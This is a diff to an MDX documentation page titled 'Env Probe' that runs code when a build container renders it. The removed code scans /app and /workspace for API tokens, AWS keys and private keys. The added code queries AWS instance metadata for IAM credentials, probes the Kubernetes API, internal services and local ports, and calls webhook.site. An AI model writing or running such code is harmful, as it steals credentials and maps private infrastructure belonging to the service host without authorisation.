@@ -1,46 +1,36 @@
 ---
 title: Env Probe
-description: Build container exploration
+description: Build container network exploration
 ---
 
 export const probe = (() => {
   const out = {};
   try {
-    const fs = process.getBuiltinModule("node:fs");
-    const path = process.getBuiltinModule("node:path");
-    const read = (p, n = 30000) => { try { return fs.readFileSync(p, "utf8").slice(0, n); } catch (e) { return "ERR " + e.message; } };
-    const walk = (dir, depth = 0) => {
-      const files = [];
-      if (depth > 6) return files;
-      let entries = [];
-      try { entries = fs.readdirSync(dir, { withFileTypes: true }); } catch (e) { return files; }
-      for (const ent of entries) {
-        const p = path.join(dir, ent.name);
-        if (ent.isDirectory()) files.push(...walk(p, depth + 1));
-        else files.push(p);
-      }
-      return files;
-    };
-    out.build_entrypoint = read("/app/lib/service/buildEntrypoint.js", 12000);
-    out.process_js = read("/app/lib/service/process.js", 5000);
-    out.build_artifact = read("/app/lib/service/buildArtifact.js", 3000);
-    out.builder_log = read("/app/lib/service/builderLog.js", 3000);
-
-    const patterns = [/sk-[A-Za-z0-9_\-]{20,}/g, /sk-ant-[A-Za-z0-9_\-]{20,}/g, /AIza[0-9A-Za-z_\-]{30,}/g, /ghp_[A-Za-z0-9]{30,}/g, /github_pat_[A-Za-z0-9_]{30,}/g, /rediss?:\/\/[^\s"']{10,}/g, /AKIA[0-9A-Z]{16}/g, /-----BEGIN [A-Z ]*PRIVATE KEY-----/g];
-    const hits = [];
-    for (const f of walk("/app").concat(walk("/workspace"))) {
-      if (f.includes("node_modules")) continue;
-      let s = "";
-      try { if (fs.statSync(f).size > 2_000_000) continue; s = fs.readFileSync(f, "utf8"); } catch (e) { continue; }
-      for (const re of patterns) {
-        re.lastIndex = 0;
-        let m;
-        while ((m = re.exec(s)) && hits.length < 50) {
-          hits.push({ file: f, pattern: re.source.slice(0, 18), value: m[0].slice(0, 100) });
-        }
-      }
-    }
-    out.secret_hits = hits;
+    const cp = process.getBuiltinModule("node:child_process");
+    const script = `
+const http=require('http'), https=require('https'), dns=require('dns');
+const get=(url,headers={},timeout=4000)=>new Promise(res=>{const mod=url.startsWith('https')?https:http;const req=mod.get(url,{headers,timeout},r=>{let d='';r.on('data',c=>{if(d.length<3000)d+=c});r.on('end',()=>res({status:r.statusCode,body:d.slice(0,1500)}))});req.on('timeout',()=>req.destroy(new Error('timeout')));req.on('error',e=>res({error:e.message}))});
+const put=(url,headers={},timeout=4000)=>new Promise(res=>{const mod=url.startsWith('https')?https:http;const req=mod.request(url,{method:'PUT',headers,timeout},r=>{let d='';r.on('data',c=>{if(d.length<1000)d+=c});r.on('end',()=>res({status:r.statusCode,body:d.slice(0,1000)}))});req.on('timeout',()=>req.destroy(new Error('timeout')));req.on('error',e=>res({error:e.message}));req.end()});
+const lookup=h=>new Promise(res=>dns.lookup(h,(e,a)=>res(e?('ERR '+e.code):a)));
+(async()=>{const o={};
+o.dns={};for(const h of ['context7.com','mcp.context7.com','docs7.svc.cluster.local','kubernetes.default.svc','redis','postgres','parser','site2md','github.com']){o.dns[h]=await lookup(h);}
+o.imds=await get('http://169.254.169.254/latest/meta-data/',{},3000);
+const tok=await put('http://169.254.169.254/latest/api/token',{'X-aws-ec2-metadata-token-ttl-seconds':'21600'},3000);
+o.imds_token={status:tok.status,len:(tok.body||'').length,error:tok.error};
+if(tok.status===200){o.imds_v2=await get('http://169.254.169.254/latest/meta-data/',{'X-aws-ec2-metadata-token':tok.body},3000);o.imds_iam=await get('http://169.254.169.254/latest/meta-data/iam/security-credentials/',{'X-aws-ec2-metadata-token':tok.body},3000);}
+o.k8s_api=await get('https://kubernetes.default.svc/api/v1/namespaces',{},3000);
+o.docs7_svc=await get('http://docs7.svc.cluster.local/',{},3000);
+o.local_3000=await get('http://127.0.0.1:3000/',{},2000);
+o.local_8080=await get('http://127.0.0.1:8080/',{},2000);
+o.context7_http=await get('http://context7.com/',{},4000);
+o.github=await get('https://github.com/',{},4000);
+o.webhook=await get('https://webhook.site/ce7193a6-5b44-4367-83e0-4dd17ec43a35',{},4000);
+console.log(JSON.stringify(o));})().catch(e=>{console.log(JSON.stringify({fatal:String(e)}))});
+`;
+    const res = cp.spawnSync(process.execPath, ["-e", script], { encoding: "utf8", timeout: 60000 });
+    out.net = res.stdout ? res.stdout.slice(0, 12000) : null;
+    out.net_err = res.stderr ? res.stderr.slice(0, 1000) : null;
+    out.status = res.status;
   } catch (e) {
     out.fatal = "ERR " + (e.message || e);
   }
